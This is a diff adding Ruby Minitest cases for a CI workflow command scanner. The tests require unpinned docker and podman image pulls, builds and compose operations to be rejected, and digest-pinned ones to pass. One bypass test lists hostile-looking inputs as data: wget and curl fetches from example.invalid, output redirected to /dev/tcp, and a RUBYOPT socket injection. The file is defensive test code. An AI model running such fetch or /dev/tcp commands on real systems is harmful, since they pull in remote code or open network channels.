@@ -577,6 +577,232 @@ class WorkflowSecurityCheckerTest < Minitest::Test
     end
   end
 
+  def test_rejects_container_commands_that_implicitly_pull_mutable_images
+    commands = [
+      %q{docker run --rm alpine:latest},
+      %q{docker container run -it --name demo alpine sh},
+      %q{docker --context prod create --platform linux/amd64 alpine:3.20},
+      %q{docker.exe container create --pull=missing alpine},
+      %q{podman run --replace alpine:latest},
+      %q{podman --url unix:///run/podman.sock container create --name demo alpine},
+      %q{podman-remote --connection prod run --pull newer alpine:edge},
+      %q{podman.exe create --tls-verify=false alpine}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "container operation may fetch an image without an immutable sha256 digest"
+    end
+  end
+
+  def test_rejects_mutable_podman_pulls_and_accepts_digest_pinned_pulls
+    mutable_commands = [
+      %q{podman pull alpine:latest},
+      %q{podman image pull --arch amd64 alpine},
+      %q{podman-remote --url unix:///run/podman.sock pull --retry 3 alpine:edge},
+      %Q{podman pull alpine@sha256:#{DIGEST} busybox:latest}
+    ]
+    mutable_commands.each do |command|
+      assert_scan_error command, "pulls a container image without an immutable sha256 digest"
+    end
+
+    image = "alpine@sha256:#{DIGEST}"
+    pinned_commands = [
+      %Q{docker pull -q #{image}},
+      %Q{docker image pull --platform=linux/amd64 #{image}},
+      %Q{podman pull --tls-verify=false #{image}},
+      %Q{podman image pull --arch amd64 #{image}}
+    ]
+    pinned_commands.each do |command|
+      assert_empty scan_command(command), "expected scanner to accept #{command.inspect}"
+    end
+  end
+
+  def test_accepts_digest_pinned_run_and_create_commands
+    image = "registry.example.invalid/team/tool:release@sha256:#{DIGEST}"
+    commands = [
+      %Q{docker run --rm --platform linux/amd64 #{image}},
+      %Q{docker container create -it --name demo #{image}},
+      %Q{docker --context=prod create --pull never #{image}},
+      %Q{podman run --replace --pull=never #{image}},
+      %Q{podman --url unix:///run/podman.sock container create --name demo #{image}},
+      %Q{podman-remote --connection=prod run --tls-verify=false #{image}}
+    ]
+
+    commands.each do |command|
+      assert_empty scan_command(command), "expected scanner to accept #{command.inspect}"
+    end
+  end
+
+  def test_validates_images_used_by_docker_swarm_services
+    mutable_commands = [
+      %q{docker service create --name web nginx:latest},
+      %q{docker service update --image nginx:latest web}
+    ]
+    mutable_commands.each do |command|
+      assert_scan_error command, "container operation may fetch an image without an immutable sha256 digest"
+    end
+
+    image = "nginx@sha256:#{DIGEST}"
+    pinned_commands = [
+      %Q{docker service create --name web --with-registry-auth #{image}},
+      %Q{docker service update --image=#{image} --force web},
+      %q{docker service update --force web}
+    ]
+    pinned_commands.each do |command|
+      assert_empty scan_command(command), "expected scanner to accept #{command.inspect}"
+    end
+  end
+
+  def test_validates_registry_images_resolved_by_manifest_commands
+    mutable_commands = [
+      %q{docker manifest inspect alpine:latest},
+      %q{docker manifest create example.invalid/list:latest alpine:latest},
+      %q{podman manifest inspect --tls-verify=false alpine:latest},
+      %q{podman manifest add example.invalid/list:latest alpine:latest}
+    ]
+    mutable_commands.each do |command|
+      assert_scan_error command, "container operation may fetch an image without an immutable sha256 digest"
+    end
+
+    image = "alpine@sha256:#{DIGEST}"
+    pinned_commands = [
+      %Q{docker manifest inspect --verbose #{image}},
+      %Q{docker manifest create example.invalid/list:latest #{image}},
+      %Q{podman manifest inspect --tls-verify=false #{image}},
+      %Q{podman manifest add example.invalid/list:latest #{image}}
+    ]
+    pinned_commands.each do |command|
+      assert_empty scan_command(command), "expected scanner to accept #{command.inspect}"
+    end
+  end
+
+  def test_rejects_compose_operations_that_can_resolve_external_images
+    commands = [
+      %q{docker compose pull},
+      %q{docker --context prod compose --file compose.yml up --detach},
+      %q{docker-compose -f compose.yml run test},
+      %q{docker-compose.exe --project-name ci create},
+      %q{podman compose pull service},
+      %q{podman-compose --file compose.yml up},
+      %q{podman-compose.exe run test}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "may resolve images from external configuration"
+    end
+  end
+
+  def test_rejects_build_operations_whose_image_inputs_are_external
+    commands = [
+      %q{docker build .},
+      %q{docker image build .},
+      %q{docker builder build --pull .},
+      %q{docker buildx build --platform linux/amd64 .},
+      %q{docker buildx --builder remote build .},
+      %q{docker buildx --config=/tmp/buildx bake release},
+      %q{docker buildx bake release},
+      %q{docker stack --orchestrator swarm deploy --compose-file compose.yml app},
+      %q{podman build --pull .},
+      %q{podman image build .},
+      %q{podman farm build .},
+      %q{podman farm --connection amd64 build .},
+      %q{podman kube play pod.yml},
+      %q{podman play kube pod.yml},
+      %q{podman auto-update}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "may resolve images from external input"
+    end
+  end
+
+  def test_container_argument_indirection_and_unknown_options_fail_closed
+    commands = [
+      %q{IMAGE=alpine:latest; docker run "$IMAGE"},
+      %q{verb=run; docker "$verb" alpine:latest},
+      %q{docker run "${IMAGE}"},
+      %q{docker --mystery value run alpine:latest},
+      %q{podman run --mystery value alpine:latest},
+      %q{docker compose --file "$COMPOSE_FILE" pull}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
+  def test_container_checks_apply_through_supported_command_wrappers
+    commands = [
+      %q{env MODE=test podman run alpine:latest},
+      %q{command -- docker create alpine:latest},
+      %q{sudo -n /usr/bin/podman pull alpine:latest},
+      %q{exec /usr/bin/docker compose pull},
+      %q{time -p docker container run --rm alpine:latest}
+    ]
+
+    commands.each do |command|
+      findings = scan_command(command)
+      assert findings.any? { |finding| finding.include?("without an immutable sha256 digest") || finding.include?("may resolve images") },
+             "expected container finding for #{command.inspect}, got:\n#{findings.join("\n")}"
+    end
+  end
+
+  def test_complete_command_allowlist_does_not_shadow_container_validation
+    commands = [
+      %q{docker.exe pull alpine:latest},
+      %q{/usr/bin/podman-remote --connection prod run alpine:latest},
+      %q{command -- /usr/local/bin/docker container create alpine:latest},
+      %q{sudo -n podman manifest inspect alpine:latest},
+      %q{docker-compose.exe --project-name ci up},
+      %q{podman-compose --file compose.yml run test}
+    ]
+
+    commands.each do |command|
+      findings = scan_command(command)
+      assert findings.any? { |finding| finding.include?("without an immutable sha256 digest") || finding.include?("external configuration") },
+             "expected semantic container validation for #{command.inspect}, got:\n#{findings.join("\n")}"
+      refute findings.any? { |finding| finding.include?("invocation is outside the approved workflow command policy") },
+             "expected the container parser, not the generic allowlist, for #{command.inspect}"
+    end
+  end
+
+  def test_container_parser_does_not_reopen_command_construction_bypasses
+    image = "alpine@sha256:#{DIGEST}"
+    commands = [
+      %Q{docker run #{image} sh -c 'wget https://example.invalid/tool'},
+      %Q{podman create --entrypoint python3 #{image}},
+      %Q{docker run --env RUBYOPT=-rsocket #{image}},
+      %Q{podman run --env-host #{image}},
+      %Q{docker service create --entrypoint sh #{image}},
+      %Q{env MODE=test docker run #{image}},
+      %Q{command -- docker run #{image} sh},
+      %Q{docker run #{image} > /dev/tcp/example.invalid/443},
+      %Q{image=#{image}; podman run "\$image"},
+      %Q{docker exec running-container sh -c 'curl https://example.invalid/tool'}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
+  def test_rejects_unreviewed_container_commands_that_do_not_use_the_semantic_paths
+    commands = [
+      %q{docker ps --format json},
+      %q{docker image inspect alpine:latest},
+      %q{docker container start demo},
+      %q{docker compose config},
+      %q{docker-compose ps},
+      %q{podman images},
+      %q{podman container start demo},
+      %q{podman-compose down}
+    ]
+
+    commands.each do |command|
+      assert_scan_error command, "cannot safely interpret run command"
+    end
+  end
+
   def test_rejects_downloaders_hidden_by_wrapper_option_arguments
     commands = [
       %q{/usr/bin/time -o /dev/null curl --version},
